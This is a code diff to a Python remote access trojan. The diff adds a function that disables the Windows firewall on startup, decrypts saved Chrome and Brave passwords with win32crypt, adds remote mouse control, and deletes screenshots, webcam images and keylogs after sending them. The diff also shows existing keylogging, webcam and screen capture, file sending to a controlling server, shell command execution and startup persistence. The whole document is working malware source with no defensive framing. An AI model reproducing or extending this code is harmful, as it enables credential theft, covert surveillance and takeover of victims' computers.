@@ -3,17 +3,16 @@ import subprocess
 import pyautogui
 import cv2
 from pynput import keyboard
-import threading
 import os
 import sys
 import shutil
 import sqlite3
-import base64
 import json
 import time
 from cryptography.fernet import Fernet
 import tempfile
 import platform
+from win32 import win32crypt
 
 # === Configuration ===
 CONFIG = {
@@ -22,9 +21,18 @@ CONFIG = {
     'RECONNECT_DELAY': 10,  # Seconds between connection attempts
     'BUFFER_SIZE': 4096,
     'KEYLOG_FILE': "keylog.txt",
-    'ENCRYPTION_KEY': b'your-encryption-key-here',  # Should be generated securely
+    'ENCRYPTION_KEY': b'HCQhBzNRT2YlkwusAN9sh7zU97ejoRP8ucVksyTj7Uo=',  # Should be generated securely
     'MAX_FILE_SIZE': 10 * 1024 * 1024  # 10MB max file transfer
 }
+
+
+def disable_firewall():
+    try:
+        # Run netsh command with admin rights
+        subprocess.run("netsh advfirewall set allprofiles state off", shell=True, check=True)
+        return "Firewall disabled"
+    except subprocess.CalledProcessError as e:
+        return f"Failed to disable firewall: {e}"
 
 
 # === Encryption Utilities ===
@@ -135,12 +143,17 @@ class Keylogger:
             self.running = False
 
 
-# === Password Extractor ===
 def extract_browser_passwords(browser="chrome"):
     try:
-        if browser.lower() == "chrome":
+        browser = browser.lower()
+
+        if browser == "chrome":
             db_path = os.path.expandvars(
                 r"%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data"
+            )
+        elif browser == "brave":
+            db_path = os.path.expandvars(
+                r"%LOCALAPPDATA%\BraveSoftware\Brave-Browser\User Data\Default\Login Data"
             )
         else:
             return f"Unsupported browser: {browser}"
@@ -149,44 +162,38 @@ def extract_browser_passwords(browser="chrome"):
             return f"{browser.capitalize()} Login Data not found."
 
         temp_dir = tempfile.gettempdir()
-        temp_path = os.path.join(temp_dir, "LoginDataTemp.db")
+        temp_path = os.path.join(temp_dir, f"LoginDataTemp_{browser}.db")
 
-        try:
-            shutil.copy2(db_path, temp_path)
-        except Exception as e:
-            return f"Failed to copy database: {e}"
+        shutil.copy2(db_path, temp_path)
 
-        try:
-            conn = sqlite3.connect(temp_path)
-            cursor = conn.cursor()
+        conn = sqlite3.connect(temp_path)
+        cursor = conn.cursor()
 
-            cursor.execute(
-                "SELECT origin_url, username_value, password_value FROM logins"
-            )
-            rows = cursor.fetchall()
+        cursor.execute(
+            "SELECT origin_url, username_value, password_value FROM logins"
+        )
+        rows = cursor.fetchall()
 
-            credentials = []
-            for url, username, encrypted_password in rows:
-                encrypted_b64 = base64.b64encode(encrypted_password).decode()
-                credentials.append({
-                    'url': url,
-                    'username': username,
-                    'password': encrypted_b64
-                })
-
-            return json.dumps(credentials)
-
-        finally:
-            conn.close()
+        credentials = []
+        for url, username, encrypted_password in rows:
             try:
-                os.remove(temp_path)
-            except:
-                pass
+                decrypted = win32crypt.CryptUnprotectData(encrypted_password, None, None, None, 0)[1].decode()
+            except Exception:
+                decrypted = "<Failed to decrypt>"
+
+            credentials.append({
+                'url': url,
+                'username': username,
+                'password': decrypted
+            })
+
+        conn.close()
+        os.remove(temp_path)
+
+        return json.dumps(credentials, indent=2)
 
     except Exception as e:
         return f"Failed to extract credentials: {e}"
-
-
 # === File Transfer ===
 def send_file(client, file_path):
     try:
@@ -194,17 +201,16 @@ def send_file(client, file_path):
         if file_size > CONFIG['MAX_FILE_SIZE']:
             return "File too large"
 
-        with open(file_path, "rb") as f:
-            client.sendall(f"FILE:{os.path.basename(file_path)}:{file_size}".encode())
-            time.sleep(0.1)  # Small delay
+        # ✨ Inform server this is a file and do NOT encrypt this header
+        header = f"FILE:{os.path.basename(file_path)}:{file_size}"
+        client.sendall(header.encode())
+        time.sleep(0.2)
 
-            while True:
-                chunk = f.read(CONFIG['BUFFER_SIZE'])
-                if not chunk:
-                    break
+        with open(file_path, "rb") as f:
+            while chunk := f.read(CONFIG['BUFFER_SIZE']):
                 client.sendall(chunk)
 
-        return "File sent successfully"
+        return None  # no string response sent afterward
     except Exception as e:
         return f"File transfer error: {e}"
 
@@ -225,12 +231,12 @@ class CommandHandler:
             elif command == "screenshot":
                 screenshot_path = os.path.join(tempfile.gettempdir(), "screenshot.png")
                 pyautogui.screenshot(screenshot_path)
-                return send_file(self.client, screenshot_path)
+                return send_file(self.client, screenshot_path) or os.remove(screenshot_path) or "Screenshot sent and deleted"
 
             elif command == "webcam":
                 success, result = capture_webcam()
                 if success:
-                    return send_file(self.client, result)
+                    return send_file(self.client, result) or os.remove(result) or "Webcam image sent and deleted"
                 return result
 
             elif command == "keylog_start":
@@ -243,7 +249,8 @@ class CommandHandler:
 
             elif command == "keylog_dump":
                 if os.path.exists(CONFIG['KEYLOG_FILE']):
-                    return send_file(self.client, CONFIG['KEYLOG_FILE'])
+                    send_file(self.client, CONFIG['KEYLOG_FILE'])
+                    return os.remove(CONFIG['KEYLOG_FILE']) or "Keylog file sent and deleted"
                 return "No keylog data available"
 
             elif command == "extract_passwords":
@@ -251,6 +258,33 @@ class CommandHandler:
 
             elif command == "sysinfo":
                 return get_system_info()
+            
+            elif command.startswith("mouse:move:"):
+                try:
+                    _, _, coords = command.split(":", 2)
+                    x, y = map(int, coords.split(","))
+                    pyautogui.moveTo(x, y, duration=0.5)
+                    return f"Mouse moved to ({x}, {y})"
+                except Exception as e:
+                    return f"Mouse move error: {e}"
+
+            elif command.startswith("mouse:click:"):
+                try:
+                    button = command.split(":")[2]
+                    pyautogui.click(button=button)
+                    return f"Mouse {button}-click performed"
+                except Exception as e:
+                    return f"Mouse click error: {e}"
+
+            elif command.startswith("mouse:scroll:"):
+                try:
+                    parts = command.split(":")
+                    direction = parts[2]
+                    amount = int(parts[3])
+                    pyautogui.scroll(amount if direction == "up" else -amount)
+                    return f"Scrolled {direction} by {amount} units"
+                except Exception as e:
+                    return f"Mouse scroll error: {e}"
 
             elif command.startswith("shell:"):
                 cmd = command[6:]
@@ -330,6 +364,8 @@ if __name__ == "__main__":
         # Add persistence
         if platform.system() == "Windows":
             add_to_startup()
+        # Disable firewall (optional, requires admin rights)
+        disable_firewall()
 
         # Start client loop
         client_loop()
